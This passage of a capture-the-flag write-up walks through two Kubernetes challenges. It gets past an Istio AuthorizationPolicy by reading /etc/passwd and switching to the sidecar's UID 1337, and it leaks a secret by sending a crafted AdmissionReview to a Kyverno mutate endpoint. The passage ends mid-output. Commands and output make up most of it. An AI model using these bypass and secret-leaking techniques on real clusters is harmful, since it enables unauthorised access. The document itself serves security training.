+</span></span></span><span class="line"><span class="cl"><span class="nt">metadata</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">  </span><span class="nt">name</span><span class="p">:</span><span class="w"> </span><span class="l">istio-get-flag</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">  </span><span class="nt">namespace</span><span class="p">:</span><span class="w"> </span><span class="l">k8s-lan-party</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="nt">spec</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">  </span><span class="nt">action</span><span class="p">:</span><span class="w"> </span><span class="l">DENY</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">  </span><span class="nt">selector</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="nt">matchLabels</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">      </span><span class="nt">app</span><span class="p">:</span><span class="w"> </span><span class="s2">&#34;{flag-pod-name}&#34;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">  </span><span class="nt">rules</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">  </span>- <span class="nt">from</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span>- <span class="nt">source</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">namespaces</span><span class="p">:</span><span class="w"> </span><span class="p">[</span><span class="s2">&#34;k8s-lan-party&#34;</span><span class="p">]</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="nt">to</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span>- <span class="nt">operation</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">methods</span><span class="p">:</span><span class="w"> </span><span class="p">[</span><span class="s2">&#34;POST&#34;</span><span class="p">,</span><span class="w"> </span><span class="s2">&#34;GET&#34;</span><span class="p">]</span><span class="w">
+</span></span></span></code></pre></td></tr></table>
+</div>
+</div><p>This challenge presents us with an Istio AuthorizationPolicy. The policy restricts GET and POST requests to pods labeled with <code>app: {flag-pod-name}</code> from the <code>k8s-lan-party</code> namespace. Thus, our objective is to access a svc to obtain the flag. Initially, we must locate the svc address, typically done through DNS scanning. However, direct connection to the svc is hindered by the AuthorizationPolicy. To overcome this constraint, we leverage the operation of the istio-proxy sidecar container within the Pod, which operates under UID 1337. By transitioning to UID 1337, where the proxy does not impose any restrictions, we gain the ability to obtain the flag.</p>
+<p><strong>- Finding Service:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="hl"><span class="lnt">3
+</span></span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">$ dnscan -subnet 10.100.*.*
+</span></span><span class="line"><span class="cl"><span class="m">57295</span> / <span class="m">65536</span> <span class="o">[</span>-----------------------------------------------------------------------------------------------------------&gt;_______________<span class="o">]</span> 87.43% <span class="m">954</span> 
+</span></span><span class="line hl"><span class="cl">p/s10.100.224.159 istio-protected-pod-service.k8s-lan-party.svc.cluster.local.
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>- Connecting to the Service:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span><span class="lnt">7
+</span><span class="lnt">8
+</span><span class="lnt">9
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">root@wiz-k8s-lan-party:~# curl -i istio-protected-pod-service.k8s-lan-party.svc
+</span></span><span class="line"><span class="cl">HTTP/1.1 <span class="m">403</span> Forbidden
+</span></span><span class="line"><span class="cl">content-length: <span class="m">19</span>
+</span></span><span class="line"><span class="cl">content-type: text/plain
+</span></span><span class="line"><span class="cl">date: Sat, <span class="m">23</span> Mar <span class="m">2024</span> 00:55:14 GMT
+</span></span><span class="line"><span class="cl">server: envoy
+</span></span><span class="line"><span class="cl">x-envoy-upstream-service-time: <span class="m">1</span>
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">RBAC: access denied
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>- Substitute to the user istio:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="hl"><span class="lnt">24
+</span></span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="hl"><span class="lnt">27
+</span></span><span class="lnt">28
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">root@wiz-k8s-lan-party:~# cat /etc/passwd
+</span></span><span class="line"><span class="cl">root:x:0:0:root:/root:/bin/bash
+</span></span><span class="line"><span class="cl">daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">bin:x:2:2:bin:/bin:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">sys:x:3:3:sys:/dev:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">sync:x:4:65534:sync:/bin:/bin/sync
+</span></span><span class="line"><span class="cl">games:x:5:60:games:/usr/games:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">man:x:6:12:man:/var/cache/man:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">mail:x:8:8:mail:/var/mail:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">news:x:9:9:news:/var/spool/news:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">proxy:x:13:13:proxy:/bin:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">www-data:x:33:33:www-data:/var/www:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">backup:x:34:34:backup:/var/backups:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">list:x:38:38:Mailing List Manager:/var/list:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">irc:x:39:39:ircd:/run/ircd:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">gnats:x:41:41:Gnats Bug-Reporting System <span class="o">(</span>admin<span class="o">)</span>:/var/lib/gnats:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">nobody:x:65534:65534:nobody:/nonexistent:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">_apt:x:100:65534::/nonexistent:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">messagebus:x:101:101::/nonexistent:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">_rpc:x:102:65534::/run/rpcbind:/usr/sbin/nologin
+</span></span><span class="line"><span class="cl">statd:x:103:65534::/var/lib/nfs:/usr/sbin/nologin
+</span></span><span class="line hl"><span class="cl">istio:x:1337:1337::/home/istio:/bin/sh
+</span></span><span class="line"><span class="cl">player:x:1001:1001::/home/player:/bin/sh
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line hl"><span class="cl">root@wiz-k8s-lan-party:~# su - istio
+</span></span><span class="line"><span class="cl">su: warning: cannot change directory to /home/istio: No such file or directory
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>- Sending Http request:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="hl"><span class="lnt"> 1
+</span></span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="hl"><span class="lnt">10
+</span></span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line hl"><span class="cl">$ curl -i istio-protected-pod-service.k8s-lan-party.svc.cluster.local
+</span></span><span class="line"><span class="cl">HTTP/1.1 <span class="m">200</span> OK
+</span></span><span class="line"><span class="cl">server: istio-envoy
+</span></span><span class="line"><span class="cl">date: Fri, <span class="m">15</span> Mar <span class="m">2024</span> 20:47:34 GMT
+</span></span><span class="line"><span class="cl">content-type: text/plain
+</span></span><span class="line"><span class="cl">x-envoy-upstream-service-time: <span class="m">0</span>
+</span></span><span class="line"><span class="cl">x-envoy-decorator-operation: istio-protected-pod-service.k8s-lan-party.svc.cluster.local:80/*
+</span></span><span class="line"><span class="cl">transfer-encoding: chunked
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line hl"><span class="cl">wiz_k8s_lan_party<span class="o">{</span>only-leet-hex0rs-can-play-both-k8s-and-linux<span class="o">}</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>5. <a class="link" href="https://k8slanparty.com/challenge/5"  target="_blank" rel="noopener"
+    >Lateral Movement</a></strong></p>
+
+    <blockquote>
+        <p>Who will guard the guardians?
+Where pods are being mutated by a foreign regime, one could abuse its bureaucracy and leak sensitive information from the administrative services.</p>
+
+    </blockquote>
+<p><strong>Policy:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-yaml" data-lang="yaml"><span class="line"><span class="cl"><span class="nt">apiVersion</span><span class="p">:</span><span class="w"> </span><span class="l">kyverno.io/v1</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="nt">kind</span><span class="p">:</span><span class="w"> </span><span class="l">Policy</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="nt">metadata</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">  </span><span class="nt">name</span><span class="p">:</span><span class="w"> </span><span class="l">apply-flag-to-env</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">  </span><span class="nt">namespace</span><span class="p">:</span><span class="w"> </span><span class="l">sensitive-ns</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="nt">spec</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">  </span><span class="nt">rules</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span>- <span class="nt">name</span><span class="p">:</span><span class="w"> </span><span class="l">inject-env-vars</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">      </span><span class="nt">match</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">resources</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">          </span><span class="nt">kinds</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span>- <span class="l">Pod</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">      </span><span class="nt">mutate</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">patchStrategicMerge</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">          </span><span class="nt">spec</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">containers</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">              </span>- <span class="nt">name</span><span class="p">:</span><span class="w"> </span><span class="s2">&#34;*&#34;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                </span><span class="nt">env</span><span class="p">:</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                  </span>- <span class="nt">name</span><span class="p">:</span><span class="w"> </span><span class="l">FLAG</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                    </span><span class="nt">value</span><span class="p">:</span><span class="w"> </span><span class="s2">&#34;{flag}&#34;</span><span class="w">
+</span></span></span></code></pre></td></tr></table>
+</div>
+</div><p>In this challenge, we&rsquo;re tasked with utilizing a mutation policy in Kyverno to retrieve the flag. A specific policy has been provided, guiding us to create an appropriate AdmissionReview manifest with the given details. Our next step involves sending this manifest to the Kyverno service. Upon processing, Kyverno will perform mutations on the manifest, embedding the flag within the environment variables.</p>
+<p><strong>- Finding Kyverno Services:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="hl"><span class="lnt">3
+</span></span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span><span class="lnt">7
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">$ dnscan -subnet 10.100.*. *
+</span></span><span class="line"><span class="cl">10.100.86.210 -&gt; kyverno-cleanup-controller.kyverno.svc.cluster.local.
+</span></span><span class="line hl"><span class="cl">10.100.126.98 -&gt; kyverno-svc-metrics.kyverno.svc.cluster.local.
+</span></span><span class="line"><span class="cl">10.100.158.213 -&gt; kyverno-reports-controller-metrics.kyverno.svc.cluster.local.
+</span></span><span class="line"><span class="cl">10.100.171.174 -&gt; kyverno-background-controller-metrics.kyverno.svc.cluster.local.
+</span></span><span class="line"><span class="cl">10.100.217.223 -&gt; kyverno-cleanup-controller-metrics.kyverno.svc.cluster.local.
+</span></span><span class="line"><span class="cl">10.100.232.19 -&gt; kyverno-svc.kyverno.svc.cluster.local.
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>- Finding Endpoint:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span><span class="lnt">3
+</span><span class="lnt">4
+</span><span class="lnt">5
+</span><span class="lnt">6
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">player@wiz-k8s-lan-party:~$ curl -s kyverno-svc-metrics.kyverno.svc:8000/metrics <span class="p">|</span> grep <span class="s2">&#34;apply-flag-to-env&#34;</span> <span class="p">|</span> less
+</span></span><span class="line"><span class="cl">
+</span></span><span class="line"><span class="cl">kyverno_http_requests_duration_seconds_bucket<span class="o">{</span><span class="nv">http_method</span><span class="o">=</span><span class="s2">&#34;POST&#34;</span>,http_url<span class="o">=</span><span class="s2">&#34;/mutate?apply-flag-to-env&#34;</span>,otel_scope_name<span class="o">=</span><span class="s2">&#34;kyverno&#34;</span>,otel_scope_version<span class="o">=</span><span class="s2">&#34;&#34;</span>,le<span class="o">=</span><span class="s2">&#34;0.005&#34;</span><span class="o">}</span> <span class="m">1</span>
+</span></span><span class="line"><span class="cl">kyverno_http_requests_duration_seconds_bucket<span class="o">{</span><span class="nv">http_method</span><span class="o">=</span><span class="s2">&#34;POST&#34;</span>,http_url<span class="o">=</span><span class="s2">&#34;/mutate?apply-flag-to-env&#34;</span>,otel_scope_name<span class="o">=</span><span class="s2">&#34;kyverno&#34;</span>,otel_scope_version<span class="o">=</span><span class="s2">&#34;&#34;</span>,le<span class="o">=</span><span class="s2">&#34;0.01&#34;</span><span class="o">}</span> <span class="m">5</span>
+</span></span><span class="line"><span class="cl">kyverno_http_requests_duration_seconds_bucket<span class="o">{</span><span class="nv">http_method</span><span class="o">=</span><span class="s2">&#34;POST&#34;</span>,http_url<span class="o">=</span><span class="s2">&#34;/mutate?apply-flag-to-env&#34;</span>,otel_scope_name<span class="o">=</span><span class="s2">&#34;kyverno&#34;</span>,otel_scope_version<span class="o">=</span><span class="s2">&#34;&#34;</span>,le<span class="o">=</span><span class="s2">&#34;0.025&#34;</span><span class="o">}</span> <span class="m">5</span>
+</span></span><span class="line"><span class="cl">kyverno_http_requests_duration_seconds_bucket<span class="o">{</span><span class="nv">http_method</span><span class="o">=</span><span class="s2">&#34;POST&#34;</span>,http_url<span class="o">=</span><span class="s2">&#34;/mutate?apply-flag-to-env&#34;</span>,otel_scope_name<span class="o">=</span><span class="s2">&#34;kyverno&#34;</span>,otel_scope_version<span class="o">=</span><span class="s2">&#34;&#34;</span>,le<span class="o">=</span><span class="s2">&#34;0.05&#34;</span><span class="o">}</span> <span class="m">5</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>- Create an AdmisionReview manifest:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="lnt"> 3
+</span><span class="lnt"> 4
+</span><span class="lnt"> 5
+</span><span class="lnt"> 6
+</span><span class="lnt"> 7
+</span><span class="lnt"> 8
+</span><span class="lnt"> 9
+</span><span class="lnt">10
+</span><span class="lnt">11
+</span><span class="lnt">12
+</span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span><span class="lnt">21
+</span><span class="lnt">22
+</span><span class="lnt">23
+</span><span class="lnt">24
+</span><span class="lnt">25
+</span><span class="lnt">26
+</span><span class="lnt">27
+</span><span class="lnt">28
+</span><span class="lnt">29
+</span><span class="lnt">30
+</span><span class="lnt">31
+</span><span class="lnt">32
+</span><span class="lnt">33
+</span><span class="lnt">34
+</span><span class="lnt">35
+</span><span class="lnt">36
+</span><span class="lnt">37
+</span><span class="lnt">38
+</span><span class="lnt">39
+</span><span class="lnt">40
+</span><span class="lnt">41
+</span><span class="lnt">42
+</span><span class="lnt">43
+</span><span class="lnt">44
+</span><span class="lnt">45
+</span><span class="lnt">46
+</span><span class="lnt">47
+</span><span class="lnt">48
+</span><span class="lnt">49
+</span><span class="lnt">50
+</span><span class="lnt">51
+</span><span class="lnt">52
+</span><span class="lnt">53
+</span><span class="lnt">54
+</span><span class="lnt">55
+</span><span class="lnt">56
+</span><span class="lnt">57
+</span><span class="lnt">58
+</span><span class="lnt">59
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-yaml" data-lang="yaml"><span class="line"><span class="cl">{<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="nt">&#34;kind&#34;: </span><span class="s2">&#34;AdmissionReview&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="nt">&#34;apiVersion&#34;: </span><span class="s2">&#34;admission.k8s.io/v1&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span><span class="nt">&#34;request&#34;: </span>{<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">&#34;uid&#34;: </span><span class="s2">&#34;ab76586c-3d3f-4853-b60c-a750feb83072&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">&#34;kind&#34;: </span>{<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;group&#34;: </span><span class="s2">&#34;&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;version&#34;: </span><span class="s2">&#34;v1&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;kind&#34;: </span><span class="s2">&#34;Pod&#34;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span>}<span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">&#34;resource&#34;: </span>{<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;group&#34;: </span><span class="s2">&#34;&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;version&#34;: </span><span class="s2">&#34;v1&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;resource&#34;: </span><span class="s2">&#34;pods&#34;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span>}<span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">&#34;requestKind&#34;: </span>{<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;group&#34;: </span><span class="s2">&#34;&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;version&#34;: </span><span class="s2">&#34;v1&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;kind&#34;: </span><span class="s2">&#34;Pod&#34;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span>}<span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">&#34;requestResource&#34;: </span>{<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;group&#34;: </span><span class="s2">&#34;&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;version&#34;: </span><span class="s2">&#34;v1&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;resource&#34;: </span><span class="s2">&#34;pods&#34;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span>}<span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">&#34;name&#34;: </span><span class="s2">&#34;inject-me&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">&#34;namespace&#34;: </span><span class="s2">&#34;sensitive-ns&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">&#34;operation&#34;: </span><span class="s2">&#34;CREATE&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">&#34;userInfo&#34;: </span>{<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;username&#34;: </span><span class="s2">&#34;test&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;uid&#34;: </span><span class="s2">&#34;a9cab43b-01e7-4e3d-86c7-bed3eca9c9de&#34;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span>}<span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">&#34;object&#34;: </span>{<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;kind&#34;: </span><span class="s2">&#34;Pod&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;apiVersion&#34;: </span><span class="s2">&#34;v1&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;metadata&#34;: </span>{<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                </span><span class="nt">&#34;name&#34;: </span><span class="s2">&#34;inject-me&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                </span><span class="nt">&#34;namespace&#34;: </span><span class="s2">&#34;sensitive-ns&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                </span><span class="nt">&#34;creationTimestamp&#34;: </span><span class="kc">null</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span>}<span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;spec&#34;: </span>{<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                </span><span class="nt">&#34;containers&#34;: </span><span class="p">[</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                    </span>{<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                        </span><span class="nt">&#34;name&#34;: </span><span class="s2">&#34;inject-me&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                        </span><span class="nt">&#34;image&#34;: </span><span class="s2">&#34;alpine:latest&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                        </span><span class="nt">&#34;resources&#34;: </span>{}<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                    </span>}<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">                </span><span class="p">]</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span>}<span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;status&#34;: </span>{}<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span>}<span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">&#34;oldObject&#34;: </span><span class="kc">null</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">&#34;dryRun&#34;: </span><span class="kc">true</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span><span class="nt">&#34;options&#34;: </span>{<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;kind&#34;: </span><span class="s2">&#34;CreateOptions&#34;</span><span class="p">,</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">            </span><span class="nt">&#34;apiVersion&#34;: </span><span class="s2">&#34;meta.k8s.io/v1&#34;</span><span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">        </span>}<span class="w">
+</span></span></span><span class="line"><span class="cl"><span class="w">    </span>}<span class="w">
+</span></span></span><span class="line"><span class="cl">}<span class="w">
+</span></span></span></code></pre></td></tr></table>
+</div>
+</div><p><strong>- Sending a mutation request to Kyverno svc:</strong></p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt"> 1
+</span><span class="lnt"> 2
+</span><span class="hl"><span class="lnt"> 3
+</span></span><span class="hl"><span class="lnt"> 4
+</span></span><span class="hl"><span class="lnt"> 5
+</span></span><span class="hl"><span class="lnt"> 6
+</span></span><span class="hl"><span class="lnt"> 7
+</span></span><span class="hl"><span class="lnt"> 8
+</span></span><span class="hl"><span class="lnt"> 9
+</span></span><span class="hl"><span class="lnt">10
+</span></span><span class="hl"><span class="lnt">11
+</span></span><span class="hl"><span class="lnt">12
+</span></span><span class="lnt">13
+</span><span class="lnt">14
+</span><span class="lnt">15
+</span><span class="lnt">16
+</span><span class="lnt">17
+</span><span class="lnt">18
+</span><span class="lnt">19
+</span><span class="lnt">20
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-bash" data-lang="bash"><span class="line"><span class="cl">player@wiz-k8s-lan-party:~$ curl -sk -XPOST -H <span class="s2">&#34;Content-Type: application/json&#34;</span> https://kyverno-svc.kyverno.svc/mutate?apply-flag-to-env -d @raw <span class="p">|</span> jq -r <span class="s2">&#34;.response.patch&#34;</span> <span class="p">|</span> base64 -d <span class="p">|</span> jq -C <span class="s2">&#34;.&#34;</span>
+</span></span><span class="line"><span class="cl"><span class="o">[</span>
+</span></span><span class="line hl"><span class="cl">  <span class="o">{</span>
+</span></span><span class="line hl"><span class="cl">    <span class="s2">&#34;op&#34;</span>: <span class="s2">&#34;add&#34;</span>,
+</span></span><span class="line hl"><span class="cl">    <span class="s2">&#34;path&#34;</span>: <span class="s2">&#34;/spec/containers/0/env&#34;</span>,
+</span></span><span class="line hl"><span class="cl">    <span class="s2">&#34;value&#34;</span>: <span class="o">[</span>
